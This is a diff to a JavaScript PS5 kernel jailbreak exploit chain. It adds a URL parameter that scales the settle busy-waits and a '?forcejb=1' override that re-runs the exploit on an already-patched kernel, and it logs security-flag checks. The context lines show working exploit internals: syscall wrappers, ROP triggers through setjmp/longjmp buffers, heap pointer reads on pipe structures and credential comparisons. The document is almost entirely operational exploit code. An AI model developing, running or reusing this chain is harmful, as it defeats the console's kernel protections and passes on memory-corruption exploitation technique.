@@ -2,6 +2,27 @@
 // Set PS5_FAST_BOOT so shared helpers can skip diagnostic-only work.
 window.__PS5_FAST_BOOT = true;
 
+// Spin-time scale for the native p12fd settle busy-waits (~8s total at 1.0).
+// ?spin=0.5 halves them; clamped to (0,1], default 1.0 = unchanged behavior.
+// Lower = faster chain, but the waits let GPU/kernel state settle, so any
+// value below 1.0 MUST be verified reliable on-console before baking in.
+window.__PS5_SPIN_SCALE = (() => {
+  try {
+    const m = /[?&]spin=([0-9]*\.?[0-9]+)/.exec(location.search || '');
+    const v = m ? parseFloat(m[1]) : 1;
+    return (isFinite(v) && v > 0 && v <= 1) ? v : 1;
+  } catch (e) { return 1; }
+})();
+
+// Opt-in full-chain override (normal JB by default). When the kernel
+// security_flags already show a jailbroken signature, the chain short-circuits
+// (restores state, lets Payload Manager relaunch) instead of re-running the
+// exploit -- the correct default, since re-exploiting an already-patched kernel
+// tends to miss (P12FD_ENTRY_MISS). Force a full re-exploit with ?forcejb=1
+// (e.g. if elfldr died without a restart). A full restart resets the flags, so
+// a clean boot runs the whole chain regardless.
+window.__PS5_FORCE_JB = /[?&]forcejb=1\b/.test(location.search || '');
+
 // Inlined from src/poc/payload.js to avoid the dynamic load on the boot path.
 function poc_syscall(id, args = []) {
   return { rax: id, address: native_context.targets.syscall_wrapper, args: args };
@@ -3382,7 +3403,7 @@ if (p12fdPostDiag2Lo !== p12fdFcredLo) {
 // original setjmp/longjmp triggers. Do not wrap it in a helper function; run
 // the pointer reads in this top-level loop instead.
 let p12fdPipePeer = null, p12fdPipeBuf = null, p12fdPipeOps = null, p12fdPipePair = null;
-const p12fdSpin = (ms) => { const p12fdUntil = Date.now() + ms; while (Date.now() < p12fdUntil) {} };
+const p12fdSpin = (ms) => { const p12fdMs = Math.max(0, Math.round(ms * (window.__PS5_SPIN_SCALE || 1))); const p12fdUntil = Date.now() + p12fdMs; while (Date.now() < p12fdUntil) {} };
 // ---- pipe_peer at pipe+0xE0: safe low32 read ----
 // f_count at P+4 (pipe+0xE4) is high32 of the peer pointer (= same heap
 // high32 as pipePtr, nonzero/not ffffffff). Avoid the high32 read at P+4
@@ -3746,7 +3767,9 @@ const p12AlreadyJb =
   p12SfQa === 0x10300n &&
   p12SfUtoken === 0x100000000n;
 probePost('p12fd-jb-check', `already=${p12AlreadyJb ? 1 : 0}|flags=0x${p12SfFlags.toString(16)}|target=0x${p12SfTarget.toString(16)}|qa=0x${p12SfQa.toString(16)}|utoken=0x${p12SfUtoken.toString(16)}|k1=${k1Count}`);
-if (p12AlreadyJb) {
+// Always-logged (no ?probes needed) so the clean-vs-jailbroken signature can be re-tuned.
+try { if (typeof logger !== 'undefined') logger.log('[+]', `jb-check: already=${p12AlreadyJb ? 1 : 0} flags=0x${p12SfFlags.toString(16)} target=0x${p12SfTarget.toString(16)} qa=0x${p12SfQa.toString(16)} utoken=0x${p12SfUtoken.toString(16)} forcejb=${window.__PS5_FORCE_JB ? 1 : 0}`); } catch (e) {}
+if (p12AlreadyJb && !window.__PS5_FORCE_JB) {
   if (!p12fdActiveRestored) { p12fdRestorePrepList([p12fdActive]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12fdActiveRestored = true; }
   verdict('ALREADY_JAILBROKEN|secflags-preset', 'pass');
   return;
